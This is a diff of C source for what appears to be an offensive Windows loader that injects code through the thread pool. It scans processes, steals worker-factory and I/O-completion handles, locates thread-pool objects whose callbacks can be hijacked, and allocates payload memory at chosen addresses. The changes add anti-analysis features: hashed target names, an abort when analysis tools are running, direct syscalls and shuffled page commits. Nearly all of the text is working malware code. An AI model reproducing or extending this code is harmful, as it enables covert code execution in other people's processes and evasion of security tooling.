+//   (g) exposes an IoCompletion handle we can duplicate (so we can fire the Callback)
+//   (h) has at least one WrQueue thread whose Win32StartAddress matches the factory's StartRoutine (ntdll!TppWorkerThread)
 //
-// RWX-reuse behavior (controlled by cbRequiredSize):
-//   For each candidate that passes (a)-(g), the scanner tries to find a reusable RWX
-//   region of at least cbRequiredSize bytes inside that process. On hit, that candidate
-//   wins immediately with bReusedRwx=TRUE / pReusedRwxBase / cbReusedRwxSize set, and
-//   the scan stops. On miss, the candidate is snapshotted into a "TP_INJECT_TARGET Fallback" struct
-//   (handles stay open) and the scan continues. If no RWX winner is found after
-//   scanning every candidate process, the stashed Fallback is promoted into g_tpInjectTarget
-//   with bReusedRwx=FALSE and the Writer process takes the classic allocate-and-flip path.
+// The first candidate that passes every gate wins. With WL_SANDBOX_CHECKS on, a running process whose image
+// name is in the analysis-tool list (WL_TOOL_HASHES) aborts the scan.
 //
-// Note on the local Fallback struct: 
-//
-// The scanner has to hold 2 candidates in flight at the same time: the one it
-// is currently evaluating (which goes into g_tpInjectTarget as FindPoolObjectInTargetPool
-// fills it) and the earlier non-RWX candidate it has already decided to keep as a
-// fallback. If the fallback also lived in g_tpInjectTarget, the next iteration's
-// FindPoolObjectInTargetPool call would overwrite it. So the fallback gets its own
-// local TP_INJECT_TARGET (handles kept open, pool-object fields snapshotted before
-// the next overwrite). The resolution logic:
-//
-//   - A later iteration finds an RWX winner, we close Fallback's handles, zero it, and the winner lands in g_tpInjectTarget.
-//   - Scan ends with no RWX winner found, we copy Fallback back into g_tpInjectTarget and the Writer takes the manual allocation path.
-//
-static BOOL FindTpInjectTargetProcess(IN SIZE_T cbRequiredSize)
+static BOOL FindTpInjectTargetProcess(VOID)
 {
     BOOL                            bResult             = FALSE;
     NTSTATUS                        ntStatus            = STATUS_SUCCESS;
@@ -651,22 +652,15 @@ static BOOL FindTpInjectTargetProcess(IN SIZE_T cbRequiredSize)
     PSYSTEM_HANDLE_INFORMATION_EX   pHandleCache        = NULL;
     DWORD                           dwCurrentProcessId  = NtCurrentProcessId();
     PSYSTEM_PROCESS_INFORMATION     pCurrentProcInfo    = NULL;
-
-#if REUSE_RWX_REGIONS
-    // Fallback slot. First qualifying candidate with NO reusable RWX is
-    // stashed here while we keep scanning for one that has RWX. If we
-    // reach the end of the process list without an RWX winner, this
-    // record is promoted into g_tpInjectTarget and the Writer process allocates manually.
-    TP_INJECT_TARGET                Fallback            = { 0 };
-    BOOL                            bFallbackSet        = FALSE;
-    
-    if (!cbRequiredSize) return FALSE;
-#else
-    (VOID)cbRequiredSize;   // Unused when RWX reuse is disabled
+    USHORT                          usWorkerFactoryType   = (USHORT)ObTypeIndexTpWorkerFactory;
+    USHORT                          usIoCompletionType    = (USHORT)ObTypeIndexIoCompletion;
+#if WL_DEBUG && WL_TARGET_COUNT
+    ULONG                           uPinnedCandidates      = 0;
 #endif
 
+
     // Fresh scan: wipe any leftover state in the global before populating it.
-    RtlZeroMemory(&g_tpInjectTarget, sizeof(g_tpInjectTarget));
+    memset(&g_tpInjectTarget, 0, sizeof(g_tpInjectTarget));
 
     if (!RunNtQuerySystemInformation((PVOID*)&pSystemProcInfo, SystemProcessInformation))
     {
@@ -680,6 +674,16 @@ static BOOL FindTpInjectTargetProcess(IN SIZE_T cbRequiredSize)
         goto _END_OF_FUNC;
     }
 
+    // The handle-table object type indexes are build-specific: read them off our own objects instead of trusting the defaults
+    if (WlQueryTypeIndexes(&usWorkerFactoryType, &usIoCompletionType))
+    {
+        DBG("[i] Object Type Indexes: TpWorkerFactory=0x%X, IoCompletion=0x%X (resolved at runtime)", usWorkerFactoryType, usIoCompletionType);
+    }
+    else
+    {
+        DBG("[i] Object Type Indexes: TpWorkerFactory=0x%X, IoCompletion=0x%X (build-specific defaults)", usWorkerFactoryType, usIoCompletionType);
+    }
+
     pCurrentProcInfo = pSystemProcInfo;
 
     while (TRUE)
@@ -690,7 +694,8 @@ static BOOL FindTpInjectTargetProcess(IN SIZE_T cbRequiredSize)
                             hStolenWorkerFactory    = NULL,
                             hStolenIoCompletion     = NULL;
         DWORD               dwCurrentPid            = (DWORD)(ULONG_PTR)pCurrentProcInfo->UniqueProcessId;
-        LPCWSTR             pwszImageName           = (pCurrentProcInfo->ImageName.Buffer ? pCurrentProcInfo->ImageName.Buffer : L"<Unknown>");
+        PWSTR               pwszBase                = NULL;
+        UINT32              uNameHash               = 0;
         BOOL                bHasParkedWorker        = FALSE;
         OBJECT_ATTRIBUTES   ObjAttr                 = { 0 };
         CLIENT_ID           ClientId                = { 0 };
@@ -709,6 +714,34 @@ static BOOL FindTpInjectTargetProcess(IN SIZE_T cbRequiredSize)
         if (dwCurrentPid <= 0x04 || dwCurrentPid == dwCurrentProcessId)
             goto _NEXT_PROCESS;
 
+        // Selection rules (--target / --exclude). The base image name is hashed (CRC32b,
+        // case-insensitive, seeded) and compared against the generated lists, so no target name is stored.
+        if (!pCurrentProcInfo->ImageName.Buffer)
+            goto _NEXT_PROCESS;
+
+        pwszBase  = WlBaseNameW(pCurrentProcInfo->ImageName.Buffer);
+        uNameHash = HashIStringW(pwszBase);
+
+        if (WL_TARGET_COUNT && !WlHashInList(WL_TARGET_HASHES, WL_TARGET_COUNT, uNameHash))
+            goto _NEXT_PROCESS;
+
+#if WL_DEBUG && WL_TARGET_COUNT
+        uPinnedCandidates++;
+#endif
+
+        if (WL_EXCLUDE_COUNT && WlHashInList(WL_EXCLUDE_HASHES, WL_EXCLUDE_COUNT, uNameHash))
+            goto _NEXT_PROCESS;
+
+        // --interactive rule 1: only processes of the loader's own logon session
+        if (WL_INTERACTIVE && pCurrentProcInfo->SessionId != NtCurrentPeb()->SessionId)
+            goto _NEXT_PROCESS;
+
+        if (WL_SANDBOX_CHECKS && WlHashInList(WL_TOOL_HASHES, WL_TOOL_HASH_COUNT, uNameHash))
+        {
+            DBG("[!] Analysis Tool Present: %ls", pwszBase);
+            goto _END_OF_FUNC;
+        }
+
         // Collect every WrQueue-parked TID in this process. We can't tell a Win32 TPP
         // worker from a non-TPP KQUEUE waiter at snapshot time (see the comment on IsThreadTppWorker),
         // so collect all candidates and filter per-thread later. Cap is generous;
@@ -721,7 +754,7 @@ static BOOL FindTpInjectTargetProcess(IN SIZE_T cbRequiredSize)
             {
                 if (uParkedTidCount >= ARRAYSIZE(hParkedTids))
                 {
-                    DBG("[!] WrQueue Thread Cap Hit In %ws (PID:%lu); Truncating At %lu", pwszImageName, dwCurrentPid, uParkedTidCount);
+                    DBG("[!] WrQueue Thread Cap Hit In %ls (PID:%lu); Truncating At %lu", pwszBase, dwCurrentPid, uParkedTidCount);
                     break;
                 }
                 hParkedTids[uParkedTidCount++] = pThreadInfo->ClientId.UniqueThread;
@@ -729,7 +762,13 @@ static BOOL FindTpInjectTargetProcess(IN SIZE_T cbRequiredSize)
             }
         }
 
-        if (!bHasParkedWorker) goto _NEXT_PROCESS;
+        if (!bHasParkedWorker)
+        {
+#if WL_DEBUG && WL_TARGET_COUNT
+            DBG("[-] %ls (PID:%lu) Dropped: No WrQueue-Parked Thread", pwszBase, dwCurrentPid);
+#endif
+            goto _NEXT_PROCESS;
+        }
 
         // OBJ_INHERIT on every handle we open here so they chain through
         // PS_ATTRIBUTE_HANDLE_LIST down to the Writer, and from there to the
@@ -744,30 +783,42 @@ static BOOL FindTpInjectTargetProcess(IN SIZE_T cbRequiredSize)
             &ObjAttr, &ClientId);
         if (!NT_SUCCESS(ntStatus) || !hCandidateProcess)
         {
-            // Access denied is the common case, so we don't log it
-            if (ntStatus != STATUS_ACCESS_DENIED)
-                DBG("[!] NtOpenProcess Failed For %ws (%lu) With Error: 0x%0.8X", pwszImageName, dwCurrentPid, ntStatus);
+            // Access denied is the usual outcome for a process we may not open; it is still why this candidate was dropped
+            DBG("%s %ls (PID:%lu) Dropped: NtOpenProcess Failed With Error: 0x%.8X", ntStatus == STATUS_ACCESS_DENIED ? "[-]" : "[!]",
+                pwszBase, dwCurrentPid, (UINT)(ntStatus));
             goto _NEXT_PROCESS;
         }
+
+#if WL_INTERACTIVE
+        // --interactive rule 2: outside any app container, medium integrity or above
+        if (!WlCanShowUi(hCandidateProcess))
+        {
+            DBG("[-] %ls (PID:%lu) Dropped: No Desktop Access (App Container Or Low Integrity)", pwszBase, dwCurrentPid);
+            goto _CLOSE_PROC_AND_CONTINUE;
+        }
+#endif
 
         // Reject WoW64 processes; our x64 payload and the x64 TP_POOL layout both assume a native 64-bit target.
         INITIALIZE_SYSCALL(g_Syscalls.ntQueryInformationProcess);
         ntStatus = (NTSTATUS)INVOKE_SYSCALL(hCandidateProcess, (ULONG_PTR)ProcessWow64Information, &ullWow64PebAddress, (ULONG_PTR)sizeof(ULONG_PTR), &uReturnedLength);
         if (!NT_SUCCESS(ntStatus) || ullWow64PebAddress != 0x00)
+        {
+            DBG("[-] %ls (PID:%lu) Dropped: Not A Native 64-bit Process (0x%.8X)", pwszBase, dwCurrentPid, (UINT)(ntStatus));
             goto _CLOSE_PROC_AND_CONTINUE;
+        }
 
         // Steal a TpWorkerFactory handle so we can fetch the TP_POOL VA
-        if (!(hStolenWorkerFactory = StealHandleOfIndexType(pHandleCache, hCandidateProcess, dwCurrentPid, (USHORT)ObTypeIndexTpWorkerFactory)))
+        if (!(hStolenWorkerFactory = StealHandleOfIndexType(pHandleCache, hCandidateProcess, dwCurrentPid, usWorkerFactoryType)))
         {
-            DBG("[!] StealHandleOfIndexType Found No Duplicatable TpWorkerFactory Handle For %ws (PID:%lu)", pwszImageName, dwCurrentPid);
+            DBG("[!] StealHandleOfIndexType Found No Duplicatable TpWorkerFactory Handle For %ls (PID:%lu)", pwszBase, dwCurrentPid);
             goto _CLOSE_PROC_AND_CONTINUE;
         }
 
         if (!QueryWorkerFactoryStartParameter(hStolenWorkerFactory, &pTpPoolVA, &dwFactoryPid, &pFactoryStartRoutine) ||
             dwFactoryPid != dwCurrentPid || !pFactoryStartRoutine)
         {
-            DBG("[!] QueryWorkerFactoryStartParameter Failed For %ws (PID:%lu, TP_POOL=0x%p, FactoryPid=%lu, StartRoutine=0x%p)",
-                pwszImageName, dwCurrentPid, pTpPoolVA, dwFactoryPid, pFactoryStartRoutine);
+            DBG("[!] QueryWorkerFactoryStartParameter Failed For %ls (PID:%lu, TP_POOL=0x%p, FactoryPid=%lu, StartRoutine=0x%p)",
+                pwszBase, dwCurrentPid, pTpPoolVA, dwFactoryPid, pFactoryStartRoutine);
             goto _CLOSE_FACTORY_AND_CONTINUE;
         }
 
@@ -778,16 +829,17 @@ static BOOL FindTpInjectTargetProcess(IN SIZE_T cbRequiredSize)
 
         // Walk the target's TP_POOL.PoolObjectList looking for a usable
         // TP_IO / TP_ALPC / TP_JOB. On success this writes the pool-object
-        // fields into g_tpInjectTarget; if this candidate ends up discarded
-        // or stashed as fallback, those fields are snapshotted (for the
-        // fallback) or overwritten (by the next iteration).
+        // fields into g_tpInjectTarget; the next iteration overwrites them.
         if (!FindPoolObjectInTargetPool(hCandidateProcess, pTpPoolVA))
+        {
+            DBG("[-] %ls (PID:%lu) Dropped: No TP_IO / TP_ALPC / TP_JOB In Its Pool", pwszBase, dwCurrentPid);
             goto _CLOSE_PROC_AND_CONTINUE;
+        }
 
         // Need an IoCompletion handle to fire the completion packet in the Flipper.
-        if (!(hStolenIoCompletion = StealHandleOfIndexType(pHandleCache, hCandidateProcess, dwCurrentPid, (USHORT)ObTypeIndexIoCompletion)))
+        if (!(hStolenIoCompletion = StealHandleOfIndexType(pHandleCache, hCandidateProcess, dwCurrentPid, usIoCompletionType)))
         {
-            DBG("[!] StealHandleOfIndexType Found No Duplicatable IoCompletion Handle For %ws (PID:%lu)", pwszImageName, dwCurrentPid);
+            DBG("[!] StealHandleOfIndexType Found No Duplicatable IoCompletion Handle For %ls (PID:%lu)", pwszBase, dwCurrentPid);
             goto _CLOSE_PROC_AND_CONTINUE;
         }
 
@@ -812,8 +864,8 @@ static BOOL FindTpInjectTargetProcess(IN SIZE_T cbRequiredSize)
                 ntStatus = (NTSTATUS)INVOKE_SYSCALL(&hCandidateThreadHandle, THREAD_ALL_ACCESS, &ObjAttr, &ClientId);
                 if (!NT_SUCCESS(ntStatus) || !hCandidateThreadHandle)
                 {
-                    DBG("[!] NtOpenThread Failed For %ws (TID:%lu) With Error: 0x%0.8X",
-                        pwszImageName, (DWORD)(ULONG_PTR)hParkedTids[uTidIdx], ntStatus);
+                    DBG("[!] NtOpenThread Failed For %ls (TID:%lu) With Error: 0x%.8X",
+                        pwszBase, (DWORD)(ULONG_PTR)hParkedTids[uTidIdx], (UINT)(ntStatus));
                     hCandidateThreadHandle = NULL;
                     continue;
                 }
@@ -822,13 +874,13 @@ static BOOL FindTpInjectTargetProcess(IN SIZE_T cbRequiredSize)
                 if (IsThreadTppWorker(hCandidateThreadHandle, pFactoryStartRoutine, &pActualStart))
                 {
                     hCandidateThreadId = hParkedTids[uTidIdx];
-                    DBG("[+] TPP Worker Confirmed: %ws (TID:%lu, Win32StartAddress=0x%p == StartRoutine)",
-                        pwszImageName, (DWORD)(ULONG_PTR)hCandidateThreadId, pActualStart);
+                    DBG("[+] TPP Worker Confirmed: %ls (TID:%lu, Win32StartAddress=0x%p == StartRoutine)",
+                        pwszBase, (DWORD)(ULONG_PTR)hCandidateThreadId, pActualStart);
                     break;
                 }
 
-                DBG("[-] Non-TPP WrQueue Thread Rejected: %ws (TID:%lu, Win32StartAddress=0x%p != StartRoutine 0x%p)",
-                    pwszImageName, (DWORD)(ULONG_PTR)hParkedTids[uTidIdx], pActualStart, pFactoryStartRoutine);
+                DBG("[-] Non-TPP WrQueue Thread Rejected: %ls (TID:%lu, Win32StartAddress=0x%p != StartRoutine 0x%p)",
+                    pwszBase, (DWORD)(ULONG_PTR)hParkedTids[uTidIdx], pActualStart, pFactoryStartRoutine);
 
                 INITIALIZE_SYSCALL(g_Syscalls.ntClose);
                 (VOID)INVOKE_SYSCALL(hCandidateThreadHandle);
@@ -838,8 +890,8 @@ static BOOL FindTpInjectTargetProcess(IN SIZE_T cbRequiredSize)
             if (!hCandidateThreadHandle)
             {
                 // None of the WrQueue threads is a genuine TPP worker. Drop the stolen IoCompletion and move on.
-                DBG("[-] No Genuine TPP Worker Among %lu WrQueue Thread(s) In %ws (PID:%lu) - Skipping",
-                    uParkedTidCount, pwszImageName, dwCurrentPid);
+                DBG("[-] No Genuine TPP Worker Among %lu WrQueue Thread(s) In %ls (PID:%lu) - Skipping",
+                    uParkedTidCount, pwszBase, dwCurrentPid);
 
                 INITIALIZE_SYSCALL(g_Syscalls.ntClose);
                 (VOID)INVOKE_SYSCALL(hStolenIoCompletion);
@@ -850,133 +902,23 @@ static BOOL FindTpInjectTargetProcess(IN SIZE_T cbRequiredSize)
         }
 
         //
-        // Current process candidate has passed every requirment. Now try to find a
-        // reusable RWX region (>= cbRequiredSize) inside it. First hit wins & nothing further is scanned.
-        //
-#if REUSE_RWX_REGIONS
-
-        {
-            PVOID   pRwxBase    = NULL;
-            SIZE_T  cbRwxSize   = 0x00;
-            BOOL    bFoundRwx   = FindRwxRegionInTarget(hCandidateProcess, cbRequiredSize, &pRwxBase, &cbRwxSize);
-
-            if (bFoundRwx)
-            {
-                // RWX winner. If we had a fallback stashed, drop it.
-                // The current candidate is strictly better (no allocate + no protection flip).
-                if (bFallbackSet)
-                {
-                    DBG("[i] Discarding Fallback (PID:%lu) In Favor Of RWX-Reuse Candidate (PID:%lu)",
-                        Fallback.dwProcessId, dwCurrentPid);
-
-                    if (Fallback.hProcess)       { INITIALIZE_SYSCALL(g_Syscalls.ntClose); (VOID)INVOKE_SYSCALL(Fallback.hProcess);       }
-                    if (Fallback.hThread)        { INITIALIZE_SYSCALL(g_Syscalls.ntClose); (VOID)INVOKE_SYSCALL(Fallback.hThread);        }
-                    if (Fallback.hIoCompletion)  { INITIALIZE_SYSCALL(g_Syscalls.ntClose); (VOID)INVOKE_SYSCALL(Fallback.hIoCompletion);  }
-                    RtlZeroMemory(&Fallback, sizeof(Fallback));
-                    bFallbackSet = FALSE;
-                }
-
-                // Fill in the fields FindPoolObjectInTargetPool didn't populate.
-                g_tpInjectTarget.dwProcessId     = dwCurrentPid;
-                g_tpInjectTarget.dwThreadId      = (DWORD)(ULONG_PTR)hCandidateThreadId;
-                g_tpInjectTarget.hProcess        = hCandidateProcess;
-                g_tpInjectTarget.hThread         = hCandidateThreadHandle;
-                g_tpInjectTarget.hIoCompletion   = hStolenIoCompletion;
-                g_tpInjectTarget.bReusedRwx      = TRUE;
-                g_tpInjectTarget.pReusedRwxBase  = pRwxBase;
-                g_tpInjectTarget.cbReusedRwxSize = cbRwxSize;
-
-                if (pCurrentProcInfo->ImageName.Buffer)
-                    lstrcpyW(g_tpInjectTarget.wszProcessName, pCurrentProcInfo->ImageName.Buffer);
-
-                DBG("[+] Target Accepted [RWX-REUSE]: %ws (PID:%lu, TID:%lu, Kind=%s)",
-                    pwszImageName, dwCurrentPid, (DWORD)(ULONG_PTR)hCandidateThreadId,
-                    (g_tpInjectTarget.TpObjectFound == TpObjectKindIo)   ? "TP_IO"   :
-                    (g_tpInjectTarget.TpObjectFound == TpObjectKindAlpc) ? "TP_ALPC" : "TP_JOB");
-                DBG("[+]   hProcess=0x%p hThread=0x%p hIoCompletion=0x%p",
-                    g_tpInjectTarget.hProcess, g_tpInjectTarget.hThread, g_tpInjectTarget.hIoCompletion);
-                DBG("[+]   OuterBase=0x%p &TP_DIRECT=0x%p &TP_DIRECT.Callback=0x%p OriginalCallback=0x%p",
-                    g_tpInjectTarget.pOuterBase, g_tpInjectTarget.pTpDirectVA,
-                    g_tpInjectTarget.pTpDirectCallbackVA, g_tpInjectTarget.pOriginalCallback);
-                DBG("[+]   Reused RWX Region: Base=0x%p Size=%lu", pRwxBase, (ULONG)cbRwxSize);
-
-                bResult = TRUE;
-                goto _END_OF_FUNC;
-            }
-
-            //
-            // No reusable RWX in this candidate. If we don't already have a fallback
-            // stashed, snapshot this one (handles stay open) and keep scanning.
-            // Otherwise discard this candidate's handles and continue.
-            //
-            if (!bFallbackSet)
-            {
-                // Copy pool-object fields out of the global before the next iteration overwrites them.
-                Fallback                 = g_tpInjectTarget;
-                Fallback.dwProcessId     = dwCurrentPid;
-                Fallback.dwThreadId      = (DWORD)(ULONG_PTR)hCandidateThreadId;
-                Fallback.hProcess        = hCandidateProcess;
-                Fallback.hThread         = hCandidateThreadHandle;
-                Fallback.hIoCompletion   = hStolenIoCompletion;
-                Fallback.bReusedRwx      = FALSE;
-                Fallback.pReusedRwxBase  = NULL;
-                Fallback.cbReusedRwxSize = 0x00;
-
-                if (pCurrentProcInfo->ImageName.Buffer)
-                    lstrcpyW(Fallback.wszProcessName, pCurrentProcInfo->ImageName.Buffer);
-
-                bFallbackSet = TRUE;
-
-                DBG("[i] Fallback Candidate Stashed (will allocate if nothing better turns up): %ws (PID:%lu, TID:%lu, Kind=%s)",
-                    pwszImageName, dwCurrentPid, (DWORD)(ULONG_PTR)hCandidateThreadId,
-                    (Fallback.TpObjectFound == TpObjectKindIo)   ? "TP_IO"   :
-                    (Fallback.TpObjectFound == TpObjectKindAlpc) ? "TP_ALPC" : "TP_JOB");
-
-                // Keep handles open for the fallback; skip the cleanup labels
-                // and go straight to the next process.
-                goto _NEXT_PROCESS;
-            }
-            else
-            {
-                DBG("[i] Already Have Fallback (PID:%lu). Discarding Non-RWX Candidate (PID:%lu)",
-                    Fallback.dwProcessId, dwCurrentPid);
-
-                if (hCandidateThreadHandle)
-                {
-                    INITIALIZE_SYSCALL(g_Syscalls.ntClose);
-                    (VOID)INVOKE_SYSCALL(hCandidateThreadHandle);
-                    hCandidateThreadHandle = NULL;
-                }
-                if (hStolenIoCompletion)
-                {
-                    INITIALIZE_SYSCALL(g_Syscalls.ntClose);
-                    (VOID)INVOKE_SYSCALL(hStolenIoCompletion);
-                    hStolenIoCompletion = NULL;
-                }
-                goto _CLOSE_PROC_AND_CONTINUE;
-            }
-        }
-#else   // REUSE_RWX_REGIONS == FALSE
-
-        //
-        // RWX reuse compiled out. First candidate that passes all structural
-        // gates wins immediately. Writer will take the classic allocate-and-flip
-        // path (bReusedRwx stays FALSE).
+        // Current process candidate has passed every requirement: accept it. The base name is kept
+        // because the context-keyed payload key (WL_CONTEXT_KEYED) is derived from it.
         //
         g_tpInjectTarget.dwProcessId     = dwCurrentPid;
         g_tpInjectTarget.dwThreadId      = (DWORD)(ULONG_PTR)hCandidateThreadId;
         g_tpInjectTarget.hProcess        = hCandidateProcess;
         g_tpInjectTarget.hThread         = hCandidateThreadHandle;
         g_tpInjectTarget.hIoCompletion   = hStolenIoCompletion;
-        g_tpInjectTarget.bReusedRwx      = FALSE;
-        g_tpInjectTarget.pReusedRwxBase  = NULL;
-        g_tpInjectTarget.cbReusedRwxSize = 0x00;
+        {
+            SIZE_T cchName = wcslen(pwszBase);
 
-        if (pCurrentProcInfo->ImageName.Buffer)
-            lstrcpyW(g_tpInjectTarget.wszProcessName, pCurrentProcInfo->ImageName.Buffer);
+            if (cchName > MAX_PATH - 1) cchName = MAX_PATH - 1;
+            memcpy(g_tpInjectTarget.wszProcessName, pwszBase, cchName * sizeof(WCHAR));
+        }
 
-        DBG("[+] Target Accepted [RWX-REUSE DISABLED]: %ws (PID:%lu, TID:%lu, Kind=%s)",
-            pwszImageName, dwCurrentPid, (DWORD)(ULONG_PTR)hCandidateThreadId,
+        DBG("[+] Target Accepted: %ls (PID:%lu, TID:%lu, Kind=%s)",
+            pwszBase, dwCurrentPid, (DWORD)(ULONG_PTR)hCandidateThreadId,
             (g_tpInjectTarget.TpObjectFound == TpObjectKindIo)   ? "TP_IO"   :
             (g_tpInjectTarget.TpObjectFound == TpObjectKindAlpc) ? "TP_ALPC" : "TP_JOB");
         DBG("[+]   hProcess=0x%p hThread=0x%p hIoCompletion=0x%p",
@@ -987,8 +929,6 @@ static BOOL FindTpInjectTargetProcess(IN SIZE_T cbRequiredSize)
 
         bResult = TRUE;
         goto _END_OF_FUNC;
-
-#endif // REUSE_RWX_REGIONS
 
 _CLOSE_FACTORY_AND_CONTINUE:
         if (hStolenWorkerFactory)
@@ -1009,41 +949,18 @@ _NEXT_PROCESS:
         pCurrentProcInfo = (PSYSTEM_PROCESS_INFORMATION)((ULONG_PTR)pCurrentProcInfo + pCurrentProcInfo->NextEntryOffset);
     }
 
-#if REUSE_RWX_REGIONS
-    // Scanned every process without an RWX-reuse winner. Promote the first
-    // stashed fallback (if any) into g_tpInjectTarget and let the Writer process allocate.
-    if (!bResult && bFallbackSet)
-    {
-        DBG("[-] No RWX-Reuse Candidate Found Anywhere. Promoting Fallback: %ws (PID:%lu, TID:%lu, Kind=%s) - Writer Will Allocate",
-            Fallback.wszProcessName, Fallback.dwProcessId, Fallback.dwThreadId,
-            (Fallback.TpObjectFound == TpObjectKindIo)   ? "TP_IO"   :
-            (Fallback.TpObjectFound == TpObjectKindAlpc) ? "TP_ALPC" : "TP_JOB");
-
-        g_tpInjectTarget = Fallback;
-        // Clear the local so the _END_OF_FUNC cleanup doesn't double-close handles that now live in the global.
-        RtlZeroMemory(&Fallback, sizeof(Fallback));
-        bFallbackSet     = FALSE;
-        bResult          = TRUE;
-    }
-#endif
-
     if (!bResult)
+    {
         DBG("[!] FindTpInjectTargetProcess: Scanned Every Process, No Candidate Met Criteria");
+#if WL_DEBUG && WL_TARGET_COUNT
+        DBG("[!] Pinned Target: %lu Running Process(es) Carried The Name - %s", uPinnedCandidates,
+            uPinnedCandidates ? "each was reached by the scan and dropped for a reason logged above" : "it is not running");
+#endif
+    }
 
 _END_OF_FUNC:
-#if REUSE_RWX_REGIONS
-    // If a fallback is still stashed (either because the RWX winner path was
-    // taken, or because of an early error exit), its handles need closing.
-    if (bFallbackSet)
-    {
-        if (Fallback.hProcess)      { INITIALIZE_SYSCALL(g_Syscalls.ntClose); (VOID)INVOKE_SYSCALL(Fallback.hProcess);      }
-        if (Fallback.hThread)       { INITIALIZE_SYSCALL(g_Syscalls.ntClose); (VOID)INVOKE_SYSCALL(Fallback.hThread);       }
-        if (Fallback.hIoCompletion) { INITIALIZE_SYSCALL(g_Syscalls.ntClose); (VOID)INVOKE_SYSCALL(Fallback.hIoCompletion); }
-    }
-#endif
-
-    if (pSystemProcInfo) HeapFree(GetProcessHeap(), 0x00, pSystemProcInfo);
-    if (pHandleCache)    HeapFree(GetProcessHeap(), 0x00, pHandleCache);
+    if (pSystemProcInfo) WlFreeLocal(pSystemProcInfo, 0);
+    if (pHandleCache)    WlFreeLocal(pHandleCache, 0);
     return bResult;
 }
 
@@ -1057,7 +974,7 @@ _END_OF_FUNC:
 #pragma region Granularity-Based Allocation
 
 //
-// Walk a fixed list of candidate base addresses and return the first one whose
+// Walk the generated list of candidate base addresses (WL_ALLOC_CANDIDATES) and return the first one whose
 // span of granularity-sized chunks is entirely MEM_FREE in the target.
 //
 static PVOID FindSuitableAddress(IN HANDLE hProcess, IN ULONG uLength, IN ULONG uGranularity, OUT PULONG puGranularityCount OPTIONAL)
@@ -1068,27 +985,6 @@ static PVOID FindSuitableAddress(IN HANDLE hProcess, IN ULONG uLength, IN ULONG 
     ULONG                       uFreeCount          = 0x00;
     NTSTATUS                    ntStatus            = STATUS_SUCCESS;
     SIZE_T                      sReturnLength       = 0x00;
-    ULONG_PTR                   puCandidates[]      = {
-        0x00000000DDDD0000,
-        0x0000000010000000,
-        0x0000000021000000,
-        0x0000000032000000,
-        0x0000000043000000,
-        0x0000000050000000,
-        0x0000000041000000,
-        0x0000000042000000,
-        0x0000000040000000,
-        0x0000000022000000,
-        0x0000000054000000,
-        0x0000000065000000,
-        0x0000000076000000,
-        0x0000000060000000,
-        0x0000000070000000,
-        0x0000000000020000,
-        0x0000000000100000,
-        0x0000000001000000,
-        0x00000000CCCC0000
-    };
 
     // Calculate how many granularity-sized chunks are needed to cover uLength
     uGranularityCount = (uLength / uGranularity) + 1;
@@ -1097,7 +993,7 @@ static PVOID FindSuitableAddress(IN HANDLE hProcess, IN ULONG uLength, IN ULONG 
 
     DBG("[i] Searching For %lu Bytes (%lu Chunks Of 0x%lX) In Handle 0x%p", uLength, uGranularityCount, uGranularity, hProcess);
 
-    for (ULONG ulIdx = 0; ulIdx < ARRAYSIZE(puCandidates); ulIdx++)
+    for (ULONG ulIdx = 0; ulIdx < WL_ALLOC_CANDIDATE_COUNT; ulIdx++)
     {
         uFreeCount = 0;
 
@@ -1105,9 +1001,9 @@ static PVOID FindSuitableAddress(IN HANDLE hProcess, IN ULONG uLength, IN ULONG 
         for (ULONG uChunk = 0; uChunk < uGranularityCount; uChunk++)
         {
             // Derive the address for this chunk cleanly from the base each iteration
-            uAddress = puCandidates[ulIdx] + ((ULONG_PTR)uChunk * uGranularity);
+            uAddress = (ULONG_PTR)WL_ALLOC_CANDIDATES[ulIdx] + ((ULONG_PTR)uChunk * uGranularity);
 
-            RtlZeroMemory(&MbiRegion, sizeof(MbiRegion));
+            memset(&MbiRegion, 0, sizeof(MbiRegion));
 
             // Run NtQueryVirtualMemory(MemoryBasicInformation)
             INITIALIZE_SYSCALL(g_Syscalls.ntQueryVirtualMemory);
@@ -1127,12 +1023,12 @@ static PVOID FindSuitableAddress(IN HANDLE hProcess, IN ULONG uLength, IN ULONG 
         // All chunks were free.
         if (uFreeCount == uGranularityCount)
         {
-            DBG("[+] Found Suitable Address: 0x%p (%lu Chunks Free)", (PVOID)puCandidates[ulIdx], uFreeCount);
-            return (PVOID)puCandidates[ulIdx];
+            DBG("[+] Found Suitable Address: 0x%p (%lu Chunks Free)", (PVOID)WL_ALLOC_CANDIDATES[ulIdx], uFreeCount);
+            return (PVOID)WL_ALLOC_CANDIDATES[ulIdx];
         }
     }
 
-    DBG("[-] No Suitable Address Found Across %lu Candidates", (ULONG)ARRAYSIZE(puCandidates));
+    DBG("[-] No Suitable Address Found Across %lu Candidates", (ULONG)WL_ALLOC_CANDIDATE_COUNT);
     return NULL;
 }
 
@@ -1140,31 +1036,49 @@ static PVOID FindSuitableAddress(IN HANDLE hProcess, IN ULONG uLength, IN ULONG 
 // Reserve each granularity-sized region at the base returned by FindSuitableAddress
 // as PAGE_NOACCESS, then commit each page inside it individually with the requested
 // protection. Granularity-based allocation keeps the payload region at a predictable
-// address and lets us shape the commit pattern per page.
+// address and lets us shape the commit pattern per page (sequential, or shuffled when
+// WL_PAGE_ORDER_RANDOM is on).
 //
 static PVOID AllocateVirtualMemory(IN HANDLE hProcess, IN ULONG uLength, IN ULONG uProtection)
 {
-    PVOID           pBaseAddress        = NULL;
-    PVOID           pTmpAddress         = NULL;
-    SIZE_T          sTmpSize            = 0x00;
-    ULONG_PTR       uGranularityAlloc   = 0x00,
-                    uPageAddress        = 0x00;
-    ULONG           uGranularitySize    = 0x00,
-                    uGranularityCount   = 0x00,
-                    uPageSize           = 0x00;
-    SYSTEM_INFO     SystemInfo          = { 0 };
-    NTSTATUS        ntStatus            = STATUS_SUCCESS;
+    PVOID                           pBaseAddress        = NULL;
+    PVOID                           pTmpAddress         = NULL;
+    SIZE_T                          sTmpSize            = 0x00;
+    ULONG_PTR                       uGranularityAlloc   = 0x00,
+                                   uPageAddress        = 0x00;
+    ULONG                           uGranularityCount   = 0x00,
+                                   uPages              = 0x00;
+    ULONG                           uOrder[256]         = { 0 };
+    WL_SYSTEM_BASIC_INFORMATION     BasicInfo           = { 0 };
+    NTSTATUS                        ntStatus            = STATUS_SUCCESS;
 
     if (!hProcess || !uLength || !uProtection)
         return NULL;
 
-    GetSystemInfo(&SystemInfo);
+    if (!WlQueryBasicInfo(&BasicInfo))
+    {
+        DBG("[!] WlQueryBasicInfo Failed");
+        return NULL;
+    }
 
